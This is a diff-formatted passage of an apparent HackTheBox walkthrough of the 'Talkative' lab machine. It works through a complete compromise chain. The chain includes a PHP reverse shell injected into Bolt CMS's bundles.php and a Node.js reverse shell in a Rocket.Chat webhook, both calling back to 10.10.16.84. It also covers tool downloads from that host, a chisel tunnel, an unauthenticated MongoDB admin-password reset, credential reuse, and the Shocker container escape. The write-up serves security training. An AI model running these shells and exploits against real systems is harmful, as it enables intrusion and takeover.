+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 10"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">nc -lnvp 443
 </code></pre>
 <p><strong>In Bolt admin:</strong></p>
 <ol>
 <li>Go to <strong>Configuration → All configuration files</strong></li>
 <li>Select <strong>bundles.php</strong></li>
-<li>Add a PHP reverse shell immediately after <code>&lt;?php</code>:</li>
+<li>Add a PHP reverse shell immediately after <code class="article-code-short">&lt;?php</code>:</li>
 </ol>
-<pre tabindex="0" aria-label="php code or terminal block 11"><code class="language-php" data-language="php">&lt;?php
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 11"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">&lt;?php
 $sock=fsockopen("10.10.16.84",443,$e,$m,30);
 $proc=proc_open("/bin/sh",array(0=&gt;$sock,1=&gt;$sock,2=&gt;$sock),$pipes);
 </code></pre>
 <ol>
 <li>Click <strong>Save changes</strong></li>
-<li>Visit <code>http://talkative.htb/bolt</code> : loading the dashboard executes <code>bundles.php</code></li>
+<li>Visit <code>http://talkative.htb/bolt</code>: loading the dashboard executes <code>bundles.php</code></li>
 </ol>
 
 <p><code>bundles.php</code> is a PHP file that Bolt CMS loads as part of its bootstrap process. By injecting PHP code into it, we make the server execute our code every time that file is included. <code>fsockopen</code> opens a TCP connection to our machine, and <code>proc_open</code> spawns a shell with its stdin/stdout/stderr connected to that socket - giving us a shell.</p>
 <h3 id="why-not-twig-ssti">Why not Twig SSTI?</h3>
 <p>The Twig template injection approach (used in other writeups) can fail due to:</p>
 <ul>
-<li>Special characters (<code>&gt;&amp;</code>) being HTML-escaped in the template editor</li>
-<li>PHP <code>exec()</code> behavior differences between versions</li>
+<li>Special characters (<code class="article-code-short">&gt;&amp;</code>) being HTML-escaped in the template editor</li>
+<li>PHP <code class="article-code-short">exec()</code> behavior differences between versions</li>
 <li>Cache not being cleared properly</li>
 </ul>
 <p>The <code>bundles.php</code> PHP injection is more reliable because it's direct PHP execution with no intermediary template engine.</p>
 
-<pre tabindex="0" aria-label="Code or terminal block 12"><code>id
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 12"><span class="article-code-toolbar" data-language="text"></span><code>id
 uid=33(www-data) gid=33(www-data) groups=33(www-data)
 
 hostname -I
@@ -227,7 +228,7 @@ hostname -I
 <ul>
 <li><strong>Admin access to a CMS = code execution.</strong> This is almost always true. CMS platforms by design let admins customize the site with code. That's the attack primitive.</li>
 <li><strong>When one exploit fails, try another path.</strong> The Twig SSTI is the "textbook" exploit here, but the PHP file edit achieves the same goal with less friction. Hackers are pragmatic - use what works.</li>
-<li><strong>Password reuse is endemic.</strong> The credentials from the Jamovi file were for <code>matt@talkative.htb</code>, but they also work for the <code>admin</code> Bolt account. try credentials on every service.</li>
+<li><strong>Password reuse is endemic.</strong> The credentials from the Jamovi file were for <code>matt@talkative.htb</code>, but they also work for the <code class="article-code-short">admin</code> Bolt account. Try credentials on every service.</li>
 <li><strong>"www-data" is not the end.</strong> We have limited privileges in this container, but it has SSH client installed - which means we can pivot.</li>
 </ul>
 <hr>
@@ -236,37 +237,37 @@ hostname -I
 <p>We're in the Bolt CMS container (172.17.0.8). Docker containers communicate with the host via a bridge network. The <strong>Docker bridge gateway</strong> (<code>172.17.0.1</code> or <code>172.18.0.1</code>) is actually the host machine's IP on the Docker network. Port 22 was filtered from the outside, but <strong>from inside a container, SSH to the host is possible</strong>.</p>
 
 <p><strong>Upgrade the shell first (needed for SSH to work interactively):</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 13"><code class="language-bash" data-language="bash">script /dev/null -c bash
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 13"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">script /dev/null -c bash
 </code></pre>
 <p><strong>SSH to the host:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 14"><code class="language-bash" data-language="bash">ssh saul@172.18.0.1
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 14"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ssh saul@172.18.0.1
 # Password: REDACTED
 </code></pre>
 <p><strong>Grab the user flag:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 15"><code class="language-bash" data-language="bash">cat ~/user.txt
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 15"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cat ~/user.txt
 # 4bbc98[redacted]bdc815e47
 </code></pre>
 
 <p>The Docker bridge gateway IP (<code>172.18.0.1</code>) is the host machine. The host runs SSH on port 22, but that port is firewalled from the internet. From inside a container on the same Docker network, that firewall rule doesn't apply - we can reach port 22 directly.</p>
-<p>The password <code>REDACTED</code> (originally associated with matt's email) is reused by saul's SSH account - another case of credential reuse.</p>
-<h3 id="why-172-18-0-1-and-not-172-17-0-1">Why <code>172.18.0.1</code> And not <code>172.17.0.1</code>?</h3>
+<p>The password <code class="article-code-short">REDACTED</code> (originally associated with matt's email) is reused by saul's SSH account - another case of credential reuse.</p>
+<h3 id="why-172-18-0-1-and-not-172-17-0-1">Why <code>172.18.0.1</code> and not <code>172.17.0.1</code>?</h3>
 <p>The machine runs two Docker bridge networks:</p>
 <ul>
-<li><code>172.17.0.0/16</code> : <code>docker0</code> bridge (where most containers live)</li>
-<li><code>172.18.0.0/16</code> : <code>br-ea74c394a147</code> bridge (where Jamovi lives)</li>
+<li><code>172.17.0.0/16</code>: <code class="article-code-short">docker0</code> bridge (where most containers live)</li>
+<li><code>172.18.0.0/16</code>: <code>br-ea74c394a147</code> bridge (where Jamovi lives)</li>
 </ul>
 <p>The Bolt container is on the <code>172.17.0.0</code> network, so the gateway is <code>172.17.0.1</code>. However, both bridge IPs are on the same host - both work for SSH. In practice, try both if one fails.</p>
 
 <ul>
 <li><strong>"Filtered" means filtered from outside, not from everywhere.</strong> SSH being filtered externally is irrelevant once you have an internal foothold. Internal networks are often far more permissive.</li>
 <li><strong>The gateway is the host.</strong> In Docker environments, <code>172.17.0.1</code> (or whatever the bridge gateway is) is almost always the physical host machine. This is a fundamental Docker networking concept every pentester must know.</li>
-<li><strong><code>script /dev/null -c bash</code> is the essential shell upgrade.</strong> Without a proper TTY, SSH won't work interactively (it can't display the password prompt correctly). This one-liner promotes our dumb shell to a proper terminal.</li>
+<li><strong><code>script /dev/null <span class="whole-word">-c</span> bash</code> is the essential shell upgrade.</strong> Without a proper TTY, SSH won't work interactively (it can't display the password prompt correctly). This one-liner promotes our dumb shell to a proper terminal.</li>
 </ul>
 <hr>
 <h2 id="step-7-docker-network-enumeration">Step 7: Docker Network Enumeration</h2>
 
 <p>As saul on the host, enumerate all Docker containers:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 16"><code class="language-bash" data-language="bash">ps auxww | grep docker
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 16"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ps auxww | grep docker
 </code></pre>
 <h3 id="what-we-learn">What we learn</h3>
 <p>From the docker-proxy processes, we can map the entire container network:</p>
@@ -279,28 +280,28 @@ hostname -I
 </tr>
 </thead>
 <tbody><tr>
-<td><code>172.18.0.2</code></td>
+<td><code class="article-code-short">172.18.0.2</code></td>
 <td>8080/8081/8082</td>
 <td>Jamovi</td>
 </tr>
 <tr>
-<td><code>172.17.0.3</code></td>
+<td><code class="article-code-short">172.17.0.3</code></td>
 <td>3000 (localhost only)</td>
 <td>Rocket.Chat</td>
 </tr>
 <tr>
-<td><code>172.17.0.2</code></td>
+<td><code class="article-code-short">172.17.0.2</code></td>
 <td>(none external)</td>
 <td>Unknown</td>
 </tr>
 <tr>
-<td><code>172.17.0.4-19</code></td>
+<td><code class="article-code-short">172.17.0.4-19</code></td>
 <td>6000-6015 (internal)</td>
 <td>Bolt instances (per-player)</td>
 </tr>
 </tbody></table>
 <p><strong>Interesting:</strong> <code>172.17.0.2</code> has no external port forward, meaning it's hidden from the outside. Scan it:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 17"><code class="language-bash" data-language="bash"># Upload a static nmap binary first
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 17"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash"># Upload a static nmap binary first
 wget http://10.10.16.84/nmap -O /dev/shm/nmap
 chmod +x /dev/shm/nmap
 
@@ -321,25 +322,25 @@ chmod +x /dev/shm/nmap
 <p>MongoDB is at <code>172.17.0.2:27017</code> - reachable from the host (saul's shell) but not from our Kali machine. <strong>Chisel</strong> is a TCP tunnel tool that creates a reverse port forward: the target connects OUT to us, and we forward a local port through that connection to MongoDB.</p>
 
 <p><strong>On Kali - start Chisel server:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 18"><code class="language-bash" data-language="bash">chisel server -p 8000 --reverse
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 18"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">chisel server -p 8000 --reverse
 </code></pre>
 <p><strong>Serve chisel to the target:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 19"><code class="language-bash" data-language="bash">python3 -m http.server 9999 -d /tmp
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 19"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">python3 -m http.server 9999 -d /tmp
 </code></pre>
 <p><strong>On the host (saul's shell) - download and connect:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 20"><code class="language-bash" data-language="bash">cd /dev/shm
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 20"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cd /dev/shm
 wget http://10.10.16.84:9999/chisel
 chmod +x chisel
 ./chisel client 10.10.16.84:8000 R:27017:172.17.0.2:27017
 </code></pre>
 <p><strong>Result:</strong> Port <code>127.0.0.1:27017</code> on our Kali machine now tunnels directly to <code>172.17.0.2:27017</code> (MongoDB inside the Docker network).</p>
 <h3 id="why-chisel">Why Chisel?</h3>
-<p>Chisel uses WebSockets over HTTP, which looks like normal web traffic. It works even through strict egress firewalls. The <code>--reverse</code> flag means the CLIENT (target) opens a tunnel to the server (us) and lets the server forward ports. This is critical because we can't reach the target directly on arbitrary ports.</p>
+<p>Chisel uses WebSockets over HTTP, which looks like normal web traffic. It works even through strict egress firewalls. The <code><span class="whole-word">--revers</span>e</code> flag means the CLIENT (target) opens a tunnel to the server (us) and lets the server forward ports. This is critical because we can't reach the target directly on arbitrary ports.</p>
 
 <ul>
 <li><strong>Pivoting is a core skill.</strong> You will almost never have a direct path from your machine to every target. Learning to tunnel through intermediate hosts is essential.</li>
-<li><strong><code>R:</code> means reverse tunnel.</strong> In Chisel, <code>R:27017:172.17.0.2:27017</code> means "on the server side (Kali), open port 27017 and forward it through the client connection to 172.17.0.2:27017". The R prefix is the key distinction.</li>
-<li><strong><code>/dev/shm</code> is your staging area.</strong> It's a RAM-based tmpfs mount that's writable, executable (usually), and gets wiped on reboot. It doesn't show up in disk forensics as easily as writing to <code>/tmp</code> or the home directory.</li>
+<li><strong><code class="article-code-short">R:</code> means reverse tunnel.</strong> In Chisel, <code>R:27017:172.17.0.2:27017</code> means "on the server side (Kali), open port 27017 and forward it through the client connection to 172.17.0.2:27017". The R prefix is the key distinction.</li>
+<li><strong><code class="article-code-short">/dev/shm</code> is your staging area.</strong> It's a RAM-based tmpfs mount that's writable, executable (usually), and gets wiped on reboot. It doesn't show up in disk forensics as easily as writing to <code class="article-code-short">/tmp</code> or the home directory.</li>
 </ul>
 <hr>
 <h2 id="step-9-rocket-chat-admin-takeover-via-mongodb">Step 9: Rocket.Chat Admin Takeover via MongoDB</h2>
@@ -347,10 +348,10 @@ chmod +x chisel
 <p>Rocket.Chat stores all its data - including user accounts and password hashes - in MongoDB. The database has <strong>no authentication</strong>, meaning anyone who can reach it has full read/write access to everything, including the ability to change any user's password.</p>
 
 <p><strong>Connect to MongoDB from Kali:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 21"><code class="language-bash" data-language="bash">mongo 127.0.0.1:27017
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 21"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">mongo 127.0.0.1:27017
 </code></pre>
 <p><strong>Enumerate the database:</strong></p>
-<pre tabindex="0" aria-label="javascript code or terminal block 22"><code class="language-javascript" data-language="javascript">show databases
+<pre data-code-bar role="group" tabindex="0" aria-label="javascript code, block 22"><span class="article-code-toolbar" data-language="javascript"></span><code class="language-javascript" data-language="javascript">show databases
 // admin, config, local, meteor
 
 use meteor
@@ -358,7 +359,7 @@ db.users.find({}, {username:1, roles:1, emails:1})
 // Shows: admin user (saul@talkative.htb, roles: ["admin"])
 </code></pre>
 <p><strong>Reset the admin password to <code>password123</code>:</strong></p>
-<pre tabindex="0" aria-label="javascript code or terminal block 23"><code class="language-javascript" data-language="javascript">db.getCollection('users').update(
+<pre data-code-bar role="group" tabindex="0" aria-label="javascript code, block 23"><span class="article-code-toolbar" data-language="javascript"></span><code class="language-javascript" data-language="javascript">db.getCollection('users').update(
   {username: "admin"},
   { $set: {"services": {"password": {"bcrypt": "$2b$10$P.REDACTED_ENCODED_LAB_MATERIAL"}}}}
 )
@@ -368,7 +369,7 @@ db.users.find({}, {username:1, roles:1, emails:1})
 
 <p>Rocket.Chat uses MongoDB as its backend database (it's built on Meteor, which uses MongoDB natively). Password hashes are stored in <code>meteor.users.services.password.bcrypt</code>. Since MongoDB has no auth, we can update this field directly. Rocket.Chat will then accept the new hash when we log in.</p>
 <h3 id="log-into-rocket-chat">Log into Rocket.Chat</h3>
-<pre tabindex="0" aria-label="Code or terminal block 24"><code>http://talkative.htb:3000
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 24"><span class="article-code-toolbar" data-language="text"></span><code>http://talkative.htb:3000
 Username: admin
 Password: REDACTED
 </code></pre>
@@ -384,16 +385,16 @@ Password: REDACTED
 <p>Rocket.Chat's <strong>Integrations</strong> feature allows admins to create webhooks - HTTP endpoints that execute JavaScript code when triggered. This is a legitimate feature for automating messages and notifications. We abuse it to run a Node.js reverse shell.</p>
 
 <p><strong>Start a listener:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 25"><code class="language-bash" data-language="bash">nc -lnvp 4444
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 25"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">nc -lnvp 4444
 </code></pre>
 <p><strong>In Rocket.Chat admin panel:</strong></p>
 <ol>
 <li>Go to <strong>Administration → Integrations → New Integration</strong></li>
 <li>Select <strong>Incoming WebHook</strong></li>
-<li>Set <strong>Post to Channel:</strong> <code>#general</code>, <strong>Post as:</strong> <code>rocket.cat</code></li>
+<li>Set <strong>Post to Channel:</strong> <code class="article-code-short">#general</code>, <strong>Post as:</strong> <code>rocket.cat</code></li>
 <li>Enable <strong>Script</strong> and paste:</li>
 </ol>
-<pre tabindex="0" aria-label="javascript code or terminal block 26"><code class="language-javascript" data-language="javascript">const require = console.log.constructor('return process.mainModule.require')();
+<pre data-code-bar role="group" tabindex="0" aria-label="javascript code, block 26"><span class="article-code-toolbar" data-language="javascript"></span><code class="language-javascript" data-language="javascript">const require = console.log.constructor('return process.mainModule.require')();
 var net = require("net"), cp = require("child_process"), sh = cp.spawn("/bin/sh", []);
 var client = new net.Socket();
 client.connect(4444, "10.10.16.84", function(){
@@ -403,18 +404,18 @@ client.connect(4444, "10.10.16.84", function(){
 });
 </code></pre>
 <ol>
-<li>Click <strong>Save Changes</strong> : copy the <strong>Webhook URL</strong> shown at the bottom</li>
+<li>Click <strong>Save Changes</strong>: copy the <strong>Webhook URL</strong> shown at the bottom</li>
 <li>Trigger the webhook:</li>
 </ol>
-<pre tabindex="0" aria-label="bash code or terminal block 27"><code class="language-bash" data-language="bash">curl http://talkative.htb:3000/hooks/YOUR_ID/YOUR_TOKEN
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 27"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl http://talkative.htb:3000/hooks/YOUR_ID/YOUR_TOKEN
 </code></pre>
-<h3 id="why-the-require-bypass-is-needed">Why the <code>require</code> Bypass is needed</h3>
+<h3 id="why-the-require-bypass-is-needed">Why the <code class="article-code-short">require</code> bypass is needed</h3>
 <p>Rocket.Chat's webhook sandbox restricts direct use of <code>require()</code>. The line:</p>
-<pre tabindex="0" aria-label="javascript code or terminal block 28"><code class="language-javascript" data-language="javascript">const require = console.log.constructor('return process.mainModule.require')();
+<pre data-code-bar role="group" tabindex="0" aria-label="javascript code, block 28"><span class="article-code-toolbar" data-language="javascript"></span><code class="language-javascript" data-language="javascript">const require = console.log.constructor('return process.mainModule.require')();
 </code></pre>
-<p>Escapes the sandbox by using <code>Function</code> constructor (accessible via <code>console.log.constructor</code>) to create a new function that returns Node.js's module system. This is a well-known sandbox escape for Rocket.Chat webhook scripts.</p>
+<p>Escapes the sandbox by using <code class="article-code-short">Function</code> constructor (accessible via <code>console.log.constructor</code>) to create a new function that returns Node.js's module system. This is a well-known sandbox escape for Rocket.Chat webhook scripts.</p>
 
-<pre tabindex="0" aria-label="Code or terminal block 29"><code>id
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 29"><span class="article-code-toolbar" data-language="text"></span><code>id
 uid=0(root) gid=0(root) groups=0(root)
 
 hostname
@@ -428,18 +429,18 @@ hostname -I
 <ul>
 <li><strong>"Script execution" features in admin panels ARE code execution.</strong> Webhooks, automation scripts, template engines, cron jobs - if an admin panel lets you run "scripts", that's RCE. Full stop.</li>
 <li><strong>Sandbox escapes are well-documented.</strong> The <code>process.mainModule.require</code> trick is documented in countless resources. Before writing custom exploits, search for known bypasses for the specific platform/version you're targeting.</li>
-<li><strong>Curl is the simplest exploit trigger.</strong> Once a webhook is configured, a single curl command is all it takes. Simple is better.</li>
+<li><strong>curl is the simplest exploit trigger.</strong> Once a webhook is configured, a single curl command is all it takes. Simple is better.</li>
 </ul>
 <hr>
 <h2 id="step-11-container-escape-via-cap-dac-read-search">Step 11: Container Escape via CAP_DAC_READ_SEARCH</h2>
 <h3 id="background-7">Background</h3>
 <p>Linux capabilities are fine-grained privileges that can be granted to processes independently of full root. The Rocket.Chat container has <code>CAP_DAC_READ_SEARCH</code> - a dangerous capability that <strong>bypasses DAC (Discretionary Access Control) read checks</strong>. Combined with the <code>open_by_handle_at()</code> system call, this allows reading ANY file on the <strong>host filesystem</strong> from inside the container.</p>
 <h3 id="verify-the-capability">Verify the capability</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 30"><code class="language-bash" data-language="bash">cat /proc/1/status | grep CapEff
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 30"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cat /proc/1/status | grep CapEff
 # CapEff: 00000000a80425fd
 </code></pre>
-<p>Decode with <code>capsh</code>:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 31"><code class="language-bash" data-language="bash">capsh --decode=00000000a80425fd
+<p>Decode with <code class="article-code-short">capsh</code>:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 31"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">capsh --decode=00000000a80425fd
 # includes cap_dac_read_search
 </code></pre>
 <h3 id="the-shocker-exploit">The Shocker Exploit</h3>
@@ -451,7 +452,7 @@ hostname -I
 <li>Open and read that file - even though it's outside our container's filesystem namespace</li>
 </ol>
 <h3 id="compile-the-exploit-on-kali">Compile the exploit on Kali</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 32"><code class="language-bash" data-language="bash">cd /tmp
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 32"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cd /tmp
 
 # Download shocker.c
 wget https://raw.githubusercontent.com/gabrtv/shocker/master/shocker.c
@@ -470,19 +471,19 @@ grep -n "etc/hosts\|root.txt" shocker.c
 x86_64-linux-gnu-gcc -o shocker shocker.c -static
 </code></pre>
 <h3 id="transfer-to-the-container">Transfer to the container</h3>
-<p>Since the container has no <code>wget</code>, <code>curl</code>, or <code>/dev/tcp</code> file access, use <strong>Node.js</strong> (which is available since Rocket.Chat is a Node.js app) to download it:</p>
+<p>Since the container has no <code class="article-code-short">wget</code>, <code class="article-code-short">curl</code>, or <code class="article-code-short">/dev/tcp</code> file access, use <strong>Node.js</strong> (which is available since Rocket.Chat is a Node.js app) to download it:</p>
 <p><strong>On Kali - serve the binary:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 33"><code class="language-bash" data-language="bash">python3 -m http.server 9999 -d /tmp
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 33"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">python3 -m http.server 9999 -d /tmp
 </code></pre>
 <p><strong>In the container - download with Node.js and wait for DONE:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 34"><code class="language-bash" data-language="bash">node -e "const h=require('http'),f=require('fs');h.get('http://10.10.16.84:9999/shocker',r=&gt;{const w=f.createWriteStream('/tmp/shocker');r.pipe(w);w.on('finish',()=&gt;{console.log('DONE');process.exit();})});"
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 34"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">node -e "const h=require('http'),f=require('fs');h.get('http://10.10.16.84:9999/shocker',r=&gt;{const w=f.createWriteStream('/tmp/shocker');r.pipe(w);w.on('finish',()=&gt;{console.log('DONE');process.exit();})});"
 </code></pre>
 <h3 id="run-the-exploit">Run the exploit</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 35"><code class="language-bash" data-language="bash">chmod +x /tmp/shocker
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 35"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">chmod +x /tmp/shocker
 /tmp/shocker
 # Press Enter when prompted
 </code></pre>
-<h3 id="why-etc-hosts-is-the-pivot-file">Why <code>/etc/hosts</code> Is the pivot file</h3>
+<h3 id="why-etc-hosts-is-the-pivot-file">Why <code>/etc/hosts</code> is the pivot file</h3>
 <p>The exploit needs a file that is <strong>bind-mounted from the host into the container</strong>. When Docker runs a container, it bind-mounts several host files into the container:</p>
 <ul>
 <li><code>/etc/hosts</code></li>
@@ -490,24 +491,24 @@ x86_64-linux-gnu-gcc -o shocker shocker.c -static
 <li><code>/etc/resolv.conf</code></li>
 </ul>
 <p>These files exist in both the container and on the host, sharing the same underlying inode. Shocker uses this shared inode as its "entry point" to walk the host filesystem.</p>
-<h3 id="why-dockerinit-doesn-t-work">Why <code>/.dockerinit</code> Doesn't work</h3>
+<h3 id="why-dockerinit-doesn-t-work">Why <code>/.dockerinit</code> doesn't work</h3>
 <p>Older Docker versions created <code>/.dockerinit</code> as a marker file inside containers. Modern Docker doesn't. The original shocker.c targets <code>/.dockerinit</code> - we must change this to a file that actually exists.</p>
 
 <ul>
 <li><strong>Container ≠ security boundary when capabilities are misconfigured.</strong> Docker containers are NOT VMs. They share the host kernel. Dangerous capabilities like <code>CAP_DAC_READ_SEARCH</code>, <code>CAP_SYS_ADMIN</code>, or <code>CAP_NET_ADMIN</code> can completely undermine container isolation.</li>
 <li><strong>Understand what you're exploiting.</strong> The Shocker exploit is elegant - it doesn't break out of the container's filesystem namespace directly. Instead, it uses a legitimate syscall (<code>open_by_handle_at</code>) in an unintended way. Understanding the primitives (inode handles, bind mounts, kernel syscalls) makes you a better attacker and defender.</li>
-<li><strong>Cross-compilation is a critical skill.</strong> Your attacker machine is ARM64. The target is x86_64. <code>x86_64-linux-gnu-gcc</code> is the cross-compiler for this. verify the target architecture before compiling.</li>
+<li><strong>Cross-compilation is a critical skill.</strong> Your attacker machine is ARM64. The target is x86_64. <code>x86_64-linux-gnu-gcc</code> is the cross-compiler for this. Verify the target architecture before compiling.</li>
 <li><strong>File transfer is often the hardest part.</strong> No wget, no curl, no /dev/tcp - but Node.js is available. Enumerate what tools exist and find creative solutions. The reasoning is: "if I can't use tool A, what else achieves the same goal?"</li>
 </ul>
 <hr>
 <h2 id="step-12-root-flag">Step 12: Root Flag</h2>
-<pre tabindex="0" aria-label="Code or terminal block 36"><code>[!] Win! /root/root.txt output follows:
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 36"><span class="article-code-toolbar" data-language="text"></span><code>[!] Win! /root/root.txt output follows:
 2158d5[redacted]a1d44b85
 </code></pre>
 <p>The Shocker exploit reads <code>/root/root.txt</code> directly from the host filesystem, even though we're inside a Docker container.</p>
 <hr>
 <h2 id="full-attack-chain-summary">Full Attack Chain Summary</h2>
-<pre tabindex="0" aria-label="Code or terminal block 37"><code>[Kali 10.10.16.84]
+<pre class="article-code-long" data-code-bar role="group" tabindex="0" aria-label="Code block 37"><span class="article-code-toolbar" data-language="text"></span><code>[Kali 10.10.16.84]
         │
         │ HTTP to port 8080
         ▼
@@ -564,7 +565,7 @@ x86_64-linux-gnu-gcc -o shocker shocker.c -static
 <h3 id="1-no-authentication-immediate-exploitation">1. No Authentication = Immediate Exploitation</h3>
 <p>Jamovi and MongoDB both had zero authentication. Any service exposed without authentication should be your first target - the attack barrier is essentially zero.</p>
 <h3 id="2-credentials-found-anywhere-used-everywhere">2. Credentials Found Anywhere, Used Everywhere</h3>
-<p>A Jamovi spreadsheet file contained Bolt CMS credentials. Those same credentials worked for SSH. spray every credential you find against every service available.</p>
+<p>A Jamovi spreadsheet file contained Bolt CMS credentials. Those same credentials worked for SSH. Spray every credential you find against every service available.</p>
 <h3 id="3-admin-cms-access-code-execution">3. Admin CMS Access = Code Execution</h3>
 <p>Whether it's Bolt CMS, WordPress, or Rocket.Chat - admin access to a web application that supports custom scripts/templates/plugins is effectively code execution. This is by design, and attackers abuse it regularly.</p>
 <h3 id="4-docker-is-not-a-security-boundary">4. Docker is Not a Security Boundary</h3>
@@ -587,23 +588,23 @@ x86_64-linux-gnu-gcc -o shocker shocker.c -static
 </tr>
 </thead>
 <tbody><tr>
-<td><code>nmap</code></td>
+<td><code class="article-code-short">nmap</code></td>
 <td>Port/service enumeration</td>
 </tr>
 <tr>
-<td><code>nc</code> (netcat)</td>
+<td><code class="article-code-short">nc</code> (netcat)</td>
 <td>Reverse shell listener</td>
 </tr>
 <tr>
-<td>R <code>system()</code></td>
+<td>R <code class="article-code-short">system()</code></td>
 <td>RCE via Jamovi Rj Editor</td>
 </tr>
 <tr>
-<td><code>base64</code></td>
+<td><code class="article-code-short">base64</code></td>
 <td>Binary file transfer</td>
 </tr>
 <tr>
-<td><code>unzip</code> / <code>python3 -m json.tool</code></td>
+<td><code class="article-code-short">unzip</code> / <code>python3 <span class="whole-word">-m</span> json.tool</code></td>
 <td>Extract OMV credentials</td>
 </tr>
 <tr>
@@ -611,15 +612,15 @@ x86_64-linux-gnu-gcc -o shocker shocker.c -static
 <td>RCE via bundles.php</td>
 </tr>
 <tr>
-<td><code>script /dev/null -c bash</code></td>
+<td><code>script /dev/null <span class="whole-word">-c</span> bash</code></td>
 <td>Shell upgrade for SSH</td>
 </tr>
 <tr>
-<td><code>chisel</code></td>
+<td><code class="article-code-short">chisel</code></td>
 <td>Reverse TCP tunnel</td>
 </tr>
 <tr>
-<td><code>mongo</code></td>
+<td><code class="article-code-short">mongo</code></td>
 <td>MongoDB client</td>
 </tr>
 <tr>
@@ -627,7 +628,7 @@ x86_64-linux-gnu-gcc -o shocker shocker.c -static
 <td>Node.js RCE</td>
 </tr>
 <tr>
-<td><code>shocker.c</code></td>
+<td><code class="article-code-short">shocker.c</code></td>
 <td>CAP_DAC_READ_SEARCH container escape</td>
 </tr>
 <tr>
@@ -635,25 +636,28 @@ x86_64-linux-gnu-gcc -o shocker shocker.c -static
 <td>Cross-compile for x86_64 from ARM64</td>
 </tr>
 <tr>
-<td>Node.js <code>http.get</code></td>
+<td>Node.js <code class="article-code-short">http.get</code></td>
 <td>File transfer in tool-less container</td>
 </tr>
 </tbody></table>
 <hr>
-<p><em>Walkthrough by: HTB Player | Machine: Talkative (Hard) | Platform: HackTheBox</em></p>13:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L25",null,{"headings":[{"id":"attack-chain","label":"Attack chain"},{"id":"step-1-reconnaissance-nmap","label":"Step 1: Reconnaissance: Nmap"},{"id":"step-2-web-enumeration","label":"Step 2: Web Enumeration"},{"id":"step-3-jamovi-rce-shell-in-container-1","label":"Step 3: Jamovi RCE: Shell in Container 1"},{"id":"step-4-credential-extraction-from-omv-file","label":"Step 4: Credential Extraction from .omv File"},{"id":"step-5-bolt-cms-code-execution-shell-in-container-2","label":"Step 5: Bolt CMS Code Execution: Shell in Container 2"},{"id":"step-6-ssh-pivot-to-host-user-flag","label":"Step 6: SSH Pivot to Host: User Flag"},{"id":"step-7-docker-network-enumeration","label":"Step 7: Docker Network Enumeration"},{"id":"step-8-chisel-tunnel-to-mongodb","label":"Step 8: Chisel Tunnel to MongoDB"},{"id":"step-9-rocket-chat-admin-takeover-via-mongodb","label":"Step 9: Rocket.Chat Admin Takeover via MongoDB"},{"id":"step-10-rocket-chat-webhook-rce-shell-in-container-3","label":"Step 10: Rocket.Chat Webhook RCE: Shell in Container 3"},{"id":"step-11-container-escape-via-cap-dac-read-search","label":"Step 11: Container Escape via CAP_DAC_READ_SEARCH"},{"id":"step-12-root-flag","label":"Step 12: Root 